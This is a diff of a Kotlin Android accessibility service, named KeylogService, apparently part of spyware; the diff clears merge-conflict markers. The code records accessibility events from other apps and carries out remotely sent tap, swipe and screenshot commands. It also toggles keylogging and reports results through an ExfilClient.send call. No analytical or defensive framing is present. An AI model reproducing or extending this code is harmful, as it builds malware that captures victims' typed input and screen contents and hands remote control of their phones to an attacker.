@@ -2,10 +2,7 @@ package com.ujicoba
 
 import android.accessibilityservice.AccessibilityService
 import android.accessibilityservice.GestureDescription
-<<<<<<< HEAD
-=======
 import android.content.Intent
->>>>>>> 0f58d4c (fix 8)
 import android.graphics.Path
 import android.os.Handler
 import android.os.Looper
@@ -16,10 +13,7 @@ class KeylogService : AccessibilityService() {
 
     private val handler = Handler(Looper.getMainLooper())
     private val active = AtomicBoolean(true)
-<<<<<<< HEAD
-=======
     @Volatile private var keylogEnabled = true
->>>>>>> 0f58d4c (fix 8)
 
     private val pollRunnable = object : Runnable {
         override fun run() {
@@ -36,10 +30,7 @@ class KeylogService : AccessibilityService() {
     }
 
     override fun onAccessibilityEvent(event: AccessibilityEvent?) {
-<<<<<<< HEAD
-=======
         if (!keylogEnabled) return
->>>>>>> 0f58d4c (fix 8)
         event ?: return
         val node = event.source
         val pkg = event.packageName?.toString() ?: ""
@@ -68,12 +59,12 @@ class KeylogService : AccessibilityService() {
                 tap(parts[1].toFloat(), parts[2].toFloat())
             }
             "swipe" -> if (parts.size >= 6) {
-                swipe(parts[1].toFloat(), parts[2].toFloat(),
-                      parts[3].toFloat(), parts[4].toFloat(),
-                      parts[5].toLong())
+                swipe(
+                    parts[1].toFloat(), parts[2].toFloat(),
+                    parts[3].toFloat(), parts[4].toFloat(),
+                    parts[5].toLong()
+                )
             }
-<<<<<<< HEAD
-=======
             "screenshot" -> {
                 val i = Intent(this, ScreenCaptureService::class.java)
                 i.action = ScreenCaptureService.ACTION_SCREENSHOT_ONCE
@@ -97,7 +88,6 @@ class KeylogService : AccessibilityService() {
                 keylogEnabled = false
                 ExfilClient.send("CMD|keylog_stop|OK")
             }
->>>>>>> 0f58d4c (fix 8)
         }
     }
 
